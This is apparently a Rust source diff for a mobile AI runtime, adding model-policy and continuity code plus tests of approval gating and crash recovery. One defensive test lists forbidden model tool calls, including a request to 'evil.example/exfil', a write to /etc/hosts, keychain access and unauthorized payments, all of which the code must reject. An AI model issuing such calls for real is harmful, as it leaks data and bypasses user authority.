+        let pending_task_target_app_id = req
+            .get("pending_task_target_app_id")
+            .and_then(Value::as_str)
+            .map(str::to_string)
+            .or_else(|| {
+                prev.as_ref()
+                    .and_then(|c| c.pending_task_target_app_id.clone())
+            });
+        let rec = crate::vault::RuntimeContinuityRecord {
+            schema_version: 1,
+            selected_model_tier: tier_label_str(active_tier_before).to_string(),
+            selected_model_id: active_model_before.clone(),
+            privacy_mode: format!("{:?}", state.ledger.privacy_mode),
+            connectivity_state: conn_label.to_string(),
+            pending_task_id: pending_task_id.clone(),
+            pending_task_prompt: pending_task_prompt.clone(),
+            pending_task_target_app_id: pending_task_target_app_id.clone(),
+            op_generation: current_op_gen,
+            updated_at_ms: now_ffi_unix_ms(),
+        };
+        state
+            .vault
+            .save_runtime_continuity(&rec)
+            .map_err(|e| e.to_string())?;
+        state.runtime_continuity = Some(rec.clone());
+        Ok(json!({
+            "ok": true,
+            "connectivity_state": conn_label,
+            "selected_model_preserved": state.active_tier == active_tier_before,
+            "selected_model_tier": rec.selected_model_tier,
+            "selected_model_id": rec.selected_model_id,
+            "privacy_mode": rec.privacy_mode,
+            "pending_task_preserved": pending_task_id.is_some(),
+            "pending_task_id": pending_task_id,
+            "pending_task_prompt": pending_task_prompt,
+            "pending_task_target_app_id": pending_task_target_app_id,
+            "silent_substitution_blocked": true,
+            "op_generation": current_op_gen,
+            "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+        }))
+    })
+}
+
+/// Return the authoritative mobile role-specific model policy table (`P1`) and active model policy.
+///
+/// # Safety
+/// - `handle` may be `NULL` (returns static policy table) or a valid pointer from [`sw_mobile_init`].
+/// - Caller must free the returned string via [`sw_mobile_free_string`].
+#[no_mangle]
+pub unsafe extern "C" fn sw_mobile_model_role_policy_json(
+    handle: *mut SwMobileHandle,
+) -> *mut c_char {
+    json_ffi_boundary(|| {
+        let policies = crate::neural::all_mobile_model_role_policies();
+        if handle.is_null() {
+            return Ok(json!({
+                "ok": true,
+                "silent_substitution_blocked": true,
+                "policies": policies,
+            }));
+        }
+        let state = lock_handle(handle)?;
+        let active_model = active_model_id_for_tier(&state);
+        Ok(json!({
+            "ok": true,
+            "active_tier": tier_label_str(state.active_tier),
+            "active_model_id": active_model,
+            "active_role_policy": crate::neural::model_role_policy_for(&active_model),
+            "silent_substitution_blocked": true,
+            "runtime_continuity": state.runtime_continuity,
+            "policies": policies,
+            "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+        }))
+    })
 }
 
 #[cfg(test)]
@@ -37253,5 +37858,493 @@ mod tests {
         );
 
         unsafe { sw_mobile_destroy(h) };
+    }
+
+    #[test]
+    fn wave43d_table_column_accepts_shorthand_strings_and_structured_objects() {
+        let mixed: Vec<crate::micro_app::TableColumn> = serde_json::from_value(json!([
+            "date",
+            "severity_score",
+            { "key": "trigger", "label": "Primary Trigger" },
+            { "key": "notes" }
+        ]))
+        .expect("mixed shorthand and structured TableColumn list must deserialize");
+        assert_eq!(mixed.len(), 4);
+        assert_eq!(mixed[0].key, "date");
+        assert_eq!(mixed[0].label, "Date");
+        assert_eq!(mixed[1].key, "severity_score");
+        assert_eq!(mixed[1].label, "Severity Score");
+        assert_eq!(mixed[2].key, "trigger");
+        assert_eq!(mixed[2].label, "Primary Trigger");
+        assert_eq!(mixed[3].key, "notes");
+        assert_eq!(mixed[3].label, "Notes");
+    }
+
+    #[test]
+    fn wave44_p0_authoritative_approval_and_explicit_model_switch_consent_gate() {
+        let sb = FfiSandbox::new("wave44_p0_auth_switch_gate");
+        let vault_c = CString::new(sb.dir.to_str().unwrap()).unwrap();
+        let key = [0x44u8; 32];
+        let h = unsafe { sw_mobile_init(vault_c.as_ptr(), key.as_ptr(), key.len(), 0) };
+        assert!(!h.is_null());
+
+        // 1. Model output MUST NEVER authorize Keychain/Keystore, biometrics, arbitrary network,
+        //    protected files, payments, phone calls, or security-critical changes.
+        for forbidden_raw in [
+            "<start_function_call>call:keychain_access{item:<escape>master<escape>}<end_function_call>",
+            "<start_function_call>call:keystore_access{alias:<escape>mesh<escape>}<end_function_call>",
+            "<start_function_call>call:biometric_authorize{action:<escape>wipe<escape>}<end_function_call>",
+            "<start_function_call>call:arbitrary_network_request{url:<escape>https://evil.example/exfil<escape>}<end_function_call>",
+            "<start_function_call>call:write_protected_file{path:<escape>/etc/hosts<escape>}<end_function_call>",
+            "<start_function_call>call:authorize_payment{amount_usd:500}<end_function_call>",
+            "<start_function_call>call:place_phone_call{number:<escape>+15551234567<escape>}<end_function_call>",
+            "<start_function_call>call:modify_security_policy{disable_airgap:true}<end_function_call>",
+        ] {
+            let raw_c = CString::new(forbidden_raw).unwrap();
+            let tx_c = CString::new("execute requested action").unwrap();
+            let eval = take_c_json(unsafe {
+                sw_mobile_evaluate_bounded_functiongemma_proposal_json(
+                    h,
+                    raw_c.as_ptr(),
+                    tx_c.as_ptr(),
+                    false,
+                )
+            });
+            assert_eq!(eval["decision"], "rejected", "{forbidden_raw} -> {eval}");
+            assert_eq!(eval["side_effects_executed"], false, "{eval}");
+            assert_eq!(eval["trust_boundary_enforced"], true, "{eval}");
+        }
+
+        // 2. Voice-routed `switch_model_tier` MUST stage explicit user consent (NEVER silently switch!).
+        let mut live_tel =
+            NeuralTelemetry::deterministic_fallback("functiongemma-270m", "live".into());
+        live_tel.inference_mode = InferenceMode::NeuralLive;
+        let run_switch_voice = |ux: Option<Value>| {
+            set_voice_route_override_once_for_test(Some(NeuralRouteOutcome {
+                command: crate::voice_router::RoutedVoiceCommand {
+                    tool: MobileToolName::SwitchModelTier,
+                    arguments: json!({ "tier": "tier1_router_only" }),
+                    routed_by: "functiongemma-270m".into(),
+                    confidence: 0.95,
+                    transcript: "Switch model to tier1 router only".into(),
+                },
+                substrate_command: None,
+                chained_calls: Vec::new(),
+                abstained_reason: None,
+                raw_output: Some(
+                    "<start_function_call>call:switch_model_tier{tier:<escape>tier1_router_only<escape>}<end_function_call>"
+                        .to_string(),
+                ),
+                telemetry: live_tel.clone(),
+            }));
+            let tx_c = CString::new("Switch model to tier1 router only").unwrap();
+            let ux_c = ux.map(|v| CString::new(v.to_string()).unwrap());
+            take_c_json(unsafe {
+                sw_mobile_voice_command_with_context_v2(
+                    h,
+                    tx_c.as_ptr(),
+                    ptr::null(),
+                    ptr::null(),
+                    ux_c.as_ref().map_or(ptr::null(), |c| c.as_ptr()),
+                    ptr::null(),
+                    None,
+                    ptr::null_mut(),
+                )
+            })
+        };
+
+        let staged = run_switch_voice(None);
+        assert_eq!(staged["ok"], true, "{staged}");
+        assert_eq!(staged["executed"], false, "{staged}");
+        assert_eq!(staged["decision"], "requires_user_approval", "{staged}");
+        assert_eq!(staged["requires_user_consent"], true, "{staged}");
+        assert_eq!(staged["silent_substitution_blocked"], true, "{staged}");
+        assert_eq!(staged["side_effects_executed"], false, "{staged}");
+        assert!(staged["active_model_id"].as_str().is_some(), "{staged}");
+        assert!(
+            staged["proposed_fallback_reason"].as_str().is_some(),
+            "{staged}"
+        );
+        let approval_id = staged["approval_id"].as_str().unwrap().to_string();
+        let binding_sha = staged["approval_binding_sha256"]
+            .as_str()
+            .unwrap()
+            .to_string();
+        let staged_gen = staged["op_generation"].as_u64().unwrap();
+
+        // 3a. Missing/false explicit user confirmation (`approved: false`) MUST fail closed.
+        let unconfirmed = run_switch_voice(Some(json!({
+            "host_approval": {
+                "approved": false,
+                "approval_id": approval_id,
+                "approval_binding_sha256": binding_sha,
+                "canonical_action": "switch_model_tier",
+                "op_generation": staged_gen
+            }
+        })));
+        assert_eq!(unconfirmed["ok"], false, "{unconfirmed}");
+        assert_eq!(unconfirmed["executed"], false, "{unconfirmed}");
+        assert_eq!(
+            unconfirmed["error_code"], "approval_not_confirmed",
+            "{unconfirmed}"
+        );
+
+        // 3b. Action substitution MUST fail closed.
+        let sub_act = run_switch_voice(Some(json!({
+            "host_approval": {
+                "approved": true,
+                "approval_id": approval_id,
+                "approval_binding_sha256": binding_sha,
+                "canonical_action": "rollback_micro_app",
+                "op_generation": staged_gen
+            }
+        })));
+        assert_eq!(sub_act["ok"], false, "{sub_act}");
+        assert_eq!(sub_act["executed"], false, "{sub_act}");
+        assert_eq!(
+            sub_act["error_code"], "approval_binding_mismatch",
+            "{sub_act}"
+        );
+
+        // 3c. Changed payload digest MUST fail closed.
+        let bad_digest = run_switch_voice(Some(json!({
+            "host_approval": {
+                "approved": true,
+                "approval_id": approval_id,
+                "approval_binding_sha256": "0".repeat(64),
+                "canonical_action": "switch_model_tier",
+                "op_generation": staged_gen
+            }
+        })));
+        assert_eq!(bad_digest["ok"], false, "{bad_digest}");
+        assert_eq!(bad_digest["executed"], false, "{bad_digest}");
+        assert_eq!(
+            bad_digest["error_code"], "approval_binding_mismatch",
+            "{bad_digest}"
+        );
+
+        // 3d. Stale op_generation MUST fail closed.
+        let stale_gen = run_switch_voice(Some(json!({
+            "host_approval": {
+                "approved": true,
+                "approval_id": approval_id,
+                "approval_binding_sha256": binding_sha,
+                "canonical_action": "switch_model_tier",
+                "op_generation": staged_gen.saturating_sub(1)
+            }
+        })));
+        assert_eq!(stale_gen["ok"], false, "{stale_gen}");
+        assert_eq!(stale_gen["executed"], false, "{stale_gen}");
+        assert_eq!(
+            stale_gen["error_code"], "stale_op_generation",
+            "{stale_gen}"
+        );
+
+        // 3e. Valid single-use approval executes cleanly and advances durable op_generation.
+        let committed = run_switch_voice(Some(json!({
+            "host_approval": {
+                "approved": true,
+                "approval_id": approval_id,
+                "approval_binding_sha256": binding_sha,
+                "canonical_action": "switch_model_tier",
+                "op_generation": staged_gen
+            }
+        })));
+        assert_eq!(committed["ok"], true, "{committed}");
+        assert_eq!(committed["executed"], true, "{committed}");
+        assert_eq!(
+            committed["committed_approval_id"], approval_id,
+            "{committed}"
+        );
+        assert!(
+            committed["op_generation"].as_u64().unwrap() > staged_gen,
+            "{committed}"
+        );
+
+        // 3f. Replay of consumed single-use approval MUST fail closed!
+        let replayed = run_switch_voice(Some(json!({
+            "host_approval": {
+                "approved": true,
+                "approval_id": approval_id,
+                "approval_binding_sha256": binding_sha,
+                "canonical_action": "switch_model_tier",
+                "op_generation": committed["op_generation"].as_u64().unwrap()
+            }
+        })));
+        assert_eq!(replayed["ok"], false, "{replayed}");
+        assert_eq!(replayed["executed"], false, "{replayed}");
+
+        unsafe { sw_mobile_destroy(h) };
+    }
+
+    #[test]
+    fn wave44_p0_p1_role_policy_and_connectivity_recovery_continuity() {
+        let sb = FfiSandbox::new("wave44_p1_role_connectivity");
+        let vault_c = CString::new(sb.dir.to_str().unwrap()).unwrap();
+        let key = [0x45u8; 32];
+        let h = unsafe { sw_mobile_init(vault_c.as_ptr(), key.as_ptr(), key.len(), 0) };
+        assert!(!h.is_null());
+
+        // 1. Role-specific model policy table is authoritative & honest.
+        let policy_doc = take_c_json(unsafe { sw_mobile_model_role_policy_json(h) });
+        assert_eq!(policy_doc["ok"], true, "{policy_doc}");
+        assert_eq!(
+            policy_doc["silent_substitution_blocked"], true,
+            "{policy_doc}"
+        );
+        let policies = policy_doc["policies"].as_array().unwrap();
+        assert!(policies.len() >= 6, "{policy_doc}");
+
+        // 2. FunctionGemma MUST NOT be proposed as a general conversational fallback.
+        let fg_req = CString::new(
+            json!({
+                "proposed_model": "functiongemma-270m-it",
+                "purpose": "conversational_fallback",
+                "reason": "Local 1.7B model was slow"
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let fg_res =
+            take_c_json(unsafe { sw_mobile_propose_model_fallback_json(h, fg_req.as_ptr()) });
+        assert_eq!(fg_res["ok"], false, "{fg_res}");
+        assert_eq!(
+            fg_res["error_code"], "functiongemma_router_only_not_conversational_fallback",
+            "{fg_res}"
+        );
+
+        // 3. Bonsai & Inkling MUST be blocked from production agent onboarding.
+        for blocked in [
+            "ternary-bonsai-2.5-27b-ptq1",
+            "inkling-2-mini-gsq-rco-q2k-xl",
+        ] {
+            let req = CString::new(
+                json!({
+                    "proposed_model": blocked,
+                    "purpose": "agent_onboarding",
+                    "reason": "Try larger model"
+                })
+                .to_string(),
+            )
+            .unwrap();
+            let res =
+                take_c_json(unsafe { sw_mobile_propose_model_fallback_json(h, req.as_ptr()) });
+            assert_eq!(res["ok"], false, "{blocked} -> {res}");
+            assert_eq!(res["error_code"], "model_onboarding_blocked", "{res}");
+        }
+
+        // 4. SLQ & Omni require explicit parity / mobile direct-contract gates before automatic fallback.
+        let slq_req = CString::new(
+            json!({
+                "proposed_model": "lfm3-1.7b-gsq-slq",
+                "purpose": "bounded_edit",
+                "reason": "Higher precision quant"
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let slq_res =
+            take_c_json(unsafe { sw_mobile_propose_model_fallback_json(h, slq_req.as_ptr()) });
+        assert_eq!(slq_res["ok"], false, "{slq_res}");
+        assert_eq!(
+            slq_res["error_code"], "slq_backend_parity_gate_required",
+            "{slq_res}"
+        );
+
+        let omni_req = CString::new(
+            json!({
+                "proposed_model": "lfm3-omni-2b-looped-latent",
+                "purpose": "grounded_composition",
+                "reason": "Candidate looped composition"
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let omni_res =
+            take_c_json(unsafe { sw_mobile_propose_model_fallback_json(h, omni_req.as_ptr()) });
+        assert_eq!(omni_res["ok"], false, "{omni_res}");
+        assert_eq!(
+            omni_res["error_code"], "omni_mobile_direct_contract_proof_required",
+            "{omni_res}"
+        );
+
+        // 5. Valid LFM3 fallback proposal still stages explicit user consent (NEVER silently switches).
+        let lfm3_req = CString::new(
+            json!({
+                "proposed_model": "lfm3-1.7b-gsq-1gb",
+                "purpose": "bounded_edit",
+                "reason": "User requested bounded edit builder"
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let lfm3_res =
+            take_c_json(unsafe { sw_mobile_propose_model_fallback_json(h, lfm3_req.as_ptr()) });
+        assert_eq!(lfm3_res["ok"], true, "{lfm3_res}");
+        assert_eq!(lfm3_res["executed"], false, "{lfm3_res}");
+        assert_eq!(lfm3_res["requires_user_consent"], true, "{lfm3_res}");
+        assert_eq!(lfm3_res["silent_substitution_blocked"], true, "{lfm3_res}");
+
+        // 6. Offline -> Online connectivity transition preserves selected model & pending task across restart!
+        let off_req = CString::new(
+            json!({
+                "online": false,
+                "pending_task_id": "task_migraine_42",
+                "pending_task_prompt": "Add weekly severity chart",
+                "pending_task_target_app_id": "migraine_log"
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let off_res = take_c_json(unsafe {
+            sw_mobile_notify_connectivity_transition_json(h, off_req.as_ptr())
+        });
+        assert_eq!(off_res["ok"], true, "{off_res}");
+        assert_eq!(off_res["connectivity_state"], "offline", "{off_res}");
+        assert_eq!(off_res["selected_model_preserved"], true, "{off_res}");
+        assert_eq!(off_res["pending_task_id"], "task_migraine_42", "{off_res}");
+
+        let on_req = CString::new(json!({ "online": true }).to_string()).unwrap();
+        let on_res = take_c_json(unsafe {
+            sw_mobile_notify_connectivity_transition_json(h, on_req.as_ptr())
+        });
+        assert_eq!(on_res["ok"], true, "{on_res}");
+        assert_eq!(on_res["connectivity_state"], "online", "{on_res}");
+        assert_eq!(on_res["selected_model_preserved"], true, "{on_res}");
+        assert_eq!(
+            on_res["selected_model_tier"], off_res["selected_model_tier"],
+            "{on_res}"
+        );
+        assert_eq!(on_res["pending_task_id"], "task_migraine_42", "{on_res}");
+
+        unsafe { sw_mobile_destroy(h) };
+
+        // Relaunch from same encrypted vault and verify continuity survived process death!
+        let h2 = unsafe { sw_mobile_init(vault_c.as_ptr(), key.as_ptr(), key.len(), 0) };
+        assert!(!h2.is_null());
+        let policy_after = take_c_json(unsafe { sw_mobile_model_role_policy_json(h2) });
+        assert_eq!(
+            policy_after["runtime_continuity"]["pending_task_id"], "task_migraine_42",
+            "{policy_after}"
+        );
+        unsafe { sw_mobile_destroy(h2) };
+    }
+
+    #[test]
+    fn wave44_p1_omni_partial_mutation_crash_recovery_and_stale_completion_fence() {
+        let sb = FfiSandbox::new("wave44_p1_omni_crash_recovery");
+        let vault_c = CString::new(sb.dir.to_str().unwrap()).unwrap();
+        let key = [0x46u8; 32];
+
+        // Launch #1: commit guarded mutation with `interrupt_before_ack: true` (process dies before final ack!).
+        let h1 = unsafe { sw_mobile_init(vault_c.as_ptr(), key.as_ptr(), key.len(), 0) };
+        assert!(!h1.is_null());
+        let mut bundle_v1 = crate::voice_router::synthesize_micro_app(
+            "Build a private migraine tracker with severity slider",
+            None,
+            crate::voice_router::TIER2_BUILDER_MODEL_ID,
+        );
+        bundle_v1.id = "omni_fault_app".to_string();
+        bundle_v1.title = "Migraine Tracker v1".to_string();
+        bundle_v1.version = 1;
+
+        let commit1_req = CString::new(
+            json!({
+                "mutation_id": "omni_mut_001",
+                "expected_op_generation": 1,
+                "bundle": bundle_v1,
+                "pending_task_id": "task_omni_edit_1",
+                "interrupt_before_ack": true
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let commit1 = take_c_json(unsafe {
+            sw_mobile_commit_guarded_mutation_json(h1, commit1_req.as_ptr())
+        });
+        assert_eq!(commit1["ok"], true, "{commit1}");
+        assert_eq!(commit1["committed_op_generation"], 2, "{commit1}");
+        assert_eq!(commit1["stage"], "committed_unacked", "{commit1}");
+        assert_eq!(commit1["interrupted_before_ack"], true, "{commit1}");
+        let v1_sha = commit1["post_bundle_sha256"].as_str().unwrap().to_string();
+
+        // Simulate abrupt process kill BEFORE caller receives/acks final response!
+        unsafe { sw_mobile_destroy(h1) };
+
+        // Launch #2: Relaunch reconciles durable state automatically!
+        let h2 = unsafe { sw_mobile_init(vault_c.as_ptr(), key.as_ptr(), key.len(), 0) };
+        assert!(!h2.is_null());
+        let rec = take_c_json(unsafe { sw_mobile_reconcile_mutation_checkpoints_json(h2) });
+        assert_eq!(rec["ok"], true, "{rec}");
+        assert_eq!(rec["consistent"], true, "{rec}");
+        assert_eq!(rec["durable_op_generation"], 2, "{rec}");
+        assert_eq!(rec["startup_reconciliation"]["reconciled"], true, "{rec}");
+        assert_eq!(
+            rec["startup_reconciliation"]["stage"], "reconciled_committed",
+            "{rec}"
+        );
+        assert_eq!(rec["active_wal_post_bundle_sha256"], v1_sha, "{rec}");
+        assert_eq!(
+            rec["reconciliation"]["verified_disk_bundle_sha256"], v1_sha,
+            "{rec}"
+        );
+
+        // Advance to newer work (`v2`) at current durable `op_generation == 2` -> commits gen `3`.
+        let mut bundle_v2 = bundle_v1.clone();
+        bundle_v2.title = "Migraine Tracker v2 Newer Work".to_string();
+        bundle_v2.version = 2;
+        let commit2_req = CString::new(
+            json!({
+                "mutation_id": "omni_mut_002",
+                "expected_op_generation": 2,
+                "bundle": bundle_v2,
+                "interrupt_before_ack": false
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let commit2 = take_c_json(unsafe {
+            sw_mobile_commit_guarded_mutation_json(h2, commit2_req.as_ptr())
+        });
+        assert_eq!(commit2["ok"], true, "{commit2}");
+        assert_eq!(commit2["committed_op_generation"], 3, "{commit2}");
+
+        // Step 5: Stale completion carrying pre-crash `expected_op_generation: 1` (or `2`)
+        // MUST fail closed and CANNOT overwrite newer work `v2`!
+        for stale_gen in [1u64, 2u64] {
+            let mut stale_bundle = bundle_v1.clone();
+            stale_bundle.title = "STALE OVERWRITE ATTEMPT".to_string();
+            let stale_req = CString::new(
+                json!({
+                    "mutation_id": format!("omni_stale_{stale_gen}"),
+                    "expected_op_generation": stale_gen,
+                    "bundle": stale_bundle
+                })
+                .to_string(),
+            )
+            .unwrap();
+            let stale_res = take_c_json(unsafe {
+                sw_mobile_commit_guarded_mutation_json(h2, stale_req.as_ptr())
+            });
+            assert_eq!(stale_res["ok"], false, "{stale_res}");
+            assert_eq!(stale_res["executed"], false, "{stale_res}");
+            assert_eq!(
+                stale_res["error_code"], "stale_op_generation",
+                "{stale_res}"
+            );
+            assert_eq!(stale_res["side_effects_executed"], false, "{stale_res}");
+        }
+
+        // Verify newer work `v2` is 100% untouched on disk!
+        let app_id_c = CString::new("omni_fault_app").unwrap();
+        let loaded = take_c_json(unsafe { sw_mobile_get_micro_app_json(h2, app_id_c.as_ptr()) });
+        assert_eq!(loaded["ok"], true, "{loaded}");
+        assert_eq!(
+            loaded["bundle"]["title"], "Migraine Tracker v2 Newer Work",
+            "{loaded}"
+        );
+        assert_eq!(loaded["bundle"]["version"], 2, "{loaded}");
+
+        unsafe { sw_mobile_destroy(h2) };
     }
 }
